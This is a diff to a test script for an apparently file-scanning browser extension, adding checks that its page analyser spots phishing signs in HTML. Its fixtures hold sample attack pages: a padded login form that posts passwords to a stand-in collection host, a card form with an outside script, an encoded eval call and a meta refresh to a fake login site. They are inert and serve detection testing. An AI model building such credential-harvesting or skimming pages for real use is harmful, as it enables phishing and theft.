@@ -7,10 +7,10 @@ import {readFileSync} from "node:fs";
 const ext = new URL("../extension/", import.meta.url).pathname;
 const background = readFileSync(ext + "background.js", "utf8");
 const pick = name => background.match(new RegExp("(async )?function " + name + "\\([\\s\\S]*?\\n}\\n"))[0];
-const {zipContents, isZip, matchSignature} = new Function(
+const {zipContents, isZip, matchSignature, fileFacts, readableText} = new Function(
   readFileSync(ext + "signatures.js", "utf8") + readFileSync(ext + "archive.js", "utf8") +
   ["sha256Hex", "onlyWhitespace", "matchSignature"].map(pick).join("\n") +
-  "; return {zipContents, isZip, matchSignature};")();
+  "; return {zipContents, isZip, matchSignature, fileFacts, readableText};")();
 
 const eicar = Buffer.from("WDVPIVAlQEFQWzRcUFpYNTQoUF4pN0NDKTd9JEVJQ0FSLVNUQU5EQVJELUFOVElWSVJVUy1URVNULUZJTEUhJEgrSCo=", "base64");
 const deflate = async bytes => new Uint8Array(await new Response(
@@ -106,5 +106,45 @@ for (const c of cases) {
   if (!ok) failures++;
   console.log(`  ${ok ? "PASS" : "FAIL"}  ${c.name.padEnd(48)} ${JSON.stringify(r.archive ?? {signature: r.match}).slice(0, 150)}`);
 }
-console.log(`\n${cases.length - failures} of ${cases.length} passed`);
+
+// Facts from the whole of a web page or script (fileFacts): what a reader of only the
+// first 3,000 characters would miss. Pages are built here; nothing is rendered or run.
+const filler = "<style>\n" + ".row-" + "x { margin: 0 auto; padding: 4px 8px; color: #333; }\n".repeat(160) + "</style>\n";
+const page = body => Buffer.from("<!doctype html><html><head><title>Document</title>" + filler + "</head><body>" + body + "</body></html>");
+const factCases = [
+  {name: "Padded smuggled login: form found past the start", name2: "Secure_Document.html",
+   bytes: page('<form action="https://collect.docs-verify.top/p" method="post"><input type="email" name="u">' +
+               '<input type="password" name="p"><button>View document</button></form>'),
+   ok: (f, start) => !/password/i.test(start) && f.passwordFields === 1 && f.firstFormAt > 3000 &&
+                     f.forms.sendTo.includes("collect.docs-verify.top") && /type="password"/.test(f.formExcerpt)},
+  {name: "Control: padded receipt has no form, script or link", name2: "receipt.html",
+   bytes: page("<h1>Receipt</h1><p>Order 4471, total 12.00</p>"),
+   ok: f => !f.forms && !f.passwordFields && !f.scripts && !f.codeSigns && !f.sitesMentioned},
+  {name: "Hidden script: decoded and run", name2: "invoice.html",
+   bytes: page("<p>Loading invoice</p><script>eval(atob('Y29uc29sZS5sb2coImluZXJ0Iik='))</script>"),
+   ok: f => f.scripts?.inline === 1 && f.codeSigns.includes("eval") && f.codeSigns.includes("atob")},
+  {name: "Password box made from a styled text box", name2: "login.html",
+   bytes: page('<form><input type="text" name="pw" style="-webkit-text-security:disc"></form>'),
+   ok: f => f.textBoxesStyledToHideTyping === 1 && f.forms.count === 1},
+  {name: "Card fields and an outside script", name2: "pay.htm",
+   bytes: page('<script src="https://cdn.pay-helper.top/a.js"></script><form><input autocomplete="cc-number" name="n"><input name="cvv"></form>'),
+   ok: f => f.cardFields === 2 && f.scripts.fromSites.includes("cdn.pay-helper.top")},
+  {name: "Meta refresh to another site", name2: "open.html",
+   bytes: page('<meta http-equiv="refresh" content="0; url=https://login.mail-check.top/">'),
+   ok: f => f.metaRefreshTo === "login.mail-check.top"},
+  {name: "Control: SVG namespace is not an outside site", name2: "chart.svg",
+   bytes: Buffer.from('<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink"><rect width="4" height="4"/></svg>'),
+   ok: f => !!f && !f.sitesMentioned && !f.forms && !f.scripts},
+  {name: "Binary file: no facts", name2: "photo.jpg", bytes: Buffer.from([0xff, 0xd8, 0xff, 0xe0, 0, 16, 74, 70, 73, 70, 0, 1, 1, 1, 0, 72]),
+   ok: f => f === null}
+];
+for (const c of factCases) {
+  const facts = fileFacts(c.name2, new Uint8Array(c.bytes));
+  const start = readableText(c.name2, new Uint8Array(c.bytes), 3000) || "";
+  const ok = !!c.ok(facts, start);
+  if (!ok) failures++;
+  console.log(`  ${ok ? "PASS" : "FAIL"}  ${c.name.padEnd(48)} ${JSON.stringify(facts).slice(0, 150)}`);
+}
+const total = cases.length + factCases.length;
+console.log(`\n${total - failures} of ${total} passed`);
 process.exit(failures ? 1 : 0);
